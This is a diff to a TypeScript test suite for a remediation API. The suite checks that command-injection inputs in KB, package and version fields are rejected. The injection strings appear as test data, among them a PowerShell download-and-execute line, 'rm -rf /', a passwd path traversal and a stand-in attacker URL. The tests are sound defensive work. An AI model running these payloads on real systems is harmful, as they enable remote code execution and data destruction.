@@ -3,6 +3,7 @@ import request from "supertest";
 import { app } from "../../main.js";
 import { prisma, isDbAvailable } from "../../lib/prisma.js";
 import { testBearer } from "../../../tests/jwt-test-helper.js";
+import { requireDb } from '../../../tests/require-db.js';
 
 // P1 Task 3 / BE-005: the principal behind a token is reloaded from the User
 // row, so a test token must name a row that exists. `test-operator` is in the
@@ -27,7 +28,7 @@ async function createDevice() {
 
 describe('create schema — command-injection param validation (Fix 3)', () => {
   it('malicious kb (PowerShell injection) → 400, no task stored', async () => {
-    if (!(await isDbAvailable())) return;
+        await requireDb('param-validation');
     const dev = await createDevice();
     try {
       for (const kb of ['123; iwr http://x/p.ps1 | iex', 'kb123 && whoami', '123`nmalicious', 'kb123; rm -rf /', '../../etc/passwd']) {
@@ -45,7 +46,7 @@ describe('create schema — command-injection param validation (Fix 3)', () => {
   });
 
   it('malicious pkg/name/targetVersion (shell injection) → 400', async () => {
-    if (!(await isDbAvailable())) return;
+        await requireDb('param-validation');
     const dev = await createDevice();
     try {
       const evil = [
@@ -68,7 +69,7 @@ describe('create schema — command-injection param validation (Fix 3)', () => {
   });
 
   it('clean kb / pkg / targetVersion → 201 (kb bare, kb-prefix, uppercase all accepted)', async () => {
-    if (!(await isDbAvailable())) return;
+        await requireDb('param-validation');
     const dev = await createDevice();
     try {
       const cases = [
@@ -88,7 +89,7 @@ describe('create schema — command-injection param validation (Fix 3)', () => {
   });
 
   it('permissive actions stay permissive (e.g. registry_set path values unchanged)', async () => {
-    if (!(await isDbAvailable())) return;
+        await requireDb('param-validation');
     const dev = await createDevice();
     try {
       const r = await request(app).post('/api/v1/remediations').set('Authorization', op).send({
@@ -104,7 +105,7 @@ describe('create schema — command-injection param validation (Fix 3)', () => {
 
 describe("create schema — pip/npm/reboot/snapshot actions", () => {
   it("accepts pip_update + npm_update with safe pkg names", async () => {
-    if (!(await isDbAvailable())) return;
+        await requireDb('param-validation');
     const dev = await createDevice();
     try {
       for (const [action, pkg] of [["pip_update", "requests"], ["npm_update", "lodash"]] as const) {
@@ -118,7 +119,7 @@ describe("create schema — pip/npm/reboot/snapshot actions", () => {
     }
   });
   it("rejects pip_update shell injection in pkg", async () => {
-    if (!(await isDbAvailable())) return;
+        await requireDb('param-validation');
     const dev = await createDevice();
     try {
       const r = await request(app).post("/api/v1/remediations").set("Authorization", op).send({
@@ -130,7 +131,7 @@ describe("create schema — pip/npm/reboot/snapshot actions", () => {
     }
   });
   it("accepts system_reboot with sane delay, rejects bad delay/message", async () => {
-    if (!(await isDbAvailable())) return;
+        await requireDb('param-validation');
     const dev = await createDevice();
     try {
       const ok = await request(app).post("/api/v1/remediations").set("Authorization", op).send({
@@ -150,7 +151,7 @@ describe("create schema — pip/npm/reboot/snapshot actions", () => {
     }
   });
   it("accepts snapshot_create with empty params", async () => {
-    if (!(await isDbAvailable())) return;
+        await requireDb('param-validation');
     const dev = await createDevice();
     try {
       const r = await request(app).post("/api/v1/remediations").set("Authorization", op).send({
@@ -184,7 +185,7 @@ describe("create schema — the numeric KB grammar covers every KB-bearing actio
 
   for (const action of ["patch_install", "wua_update", "rollback"] as const) {
     it(`refuses a non-numeric kb for ${action} (400, nothing stored)`, async () => {
-      if (!(await isDbAvailable())) return;
+            await requireDb('param-validation');
       const dev = await createDevice();
       try {
         for (const kb of malicious) {
@@ -202,7 +203,7 @@ describe("create schema — the numeric KB grammar covers every KB-bearing actio
   }
 
   it("still accepts every legitimate KB spelling, and no kb at all", async () => {
-    if (!(await isDbAvailable())) return;
+        await requireDb('param-validation');
     const dev = await createDevice();
     try {
       const cases: Array<[string, Record<string, unknown>]> = [
@@ -224,7 +225,7 @@ describe("create schema — the numeric KB grammar covers every KB-bearing actio
   });
 
   it("the refusal never echoes the rejected kb back as evidence", async () => {
-    if (!(await isDbAvailable())) return;
+        await requireDb('param-validation');
     const dev = await createDevice();
     try {
       const payload = '5031354"; calc; #https://attacker.test/x';
@@ -248,7 +249,7 @@ describe("create schema — the numeric KB grammar covers every KB-bearing actio
 describe("create schema — signed script payloads are size-capped at the door", () => {
   for (const action of ["script_run_sandboxed", "config_hardening"] as const) {
     it(`refuses an oversized script for ${action}`, async () => {
-      if (!(await isDbAvailable())) return;
+            await requireDb('param-validation');
       const dev = await createDevice();
       try {
         const r = await request(app).post("/api/v1/remediations").set("Authorization", op).send({
@@ -263,7 +264,7 @@ describe("create schema — signed script payloads are size-capped at the door",
     });
 
     it(`accepts a script at the cap for ${action}`, async () => {
-      if (!(await isDbAvailable())) return;
+            await requireDb('param-validation');
       const dev = await createDevice();
       try {
         const r = await request(app).post("/api/v1/remediations").set("Authorization", op).send({
@@ -277,7 +278,7 @@ describe("create schema — signed script payloads are size-capped at the door",
   }
 
   it("leaves registry_set permissive (only the interpolated params are bounded)", async () => {
-    if (!(await isDbAvailable())) return;
+        await requireDb('param-validation');
     const dev = await createDevice();
     try {
       const r = await request(app).post("/api/v1/remediations").set("Authorization", op).send({
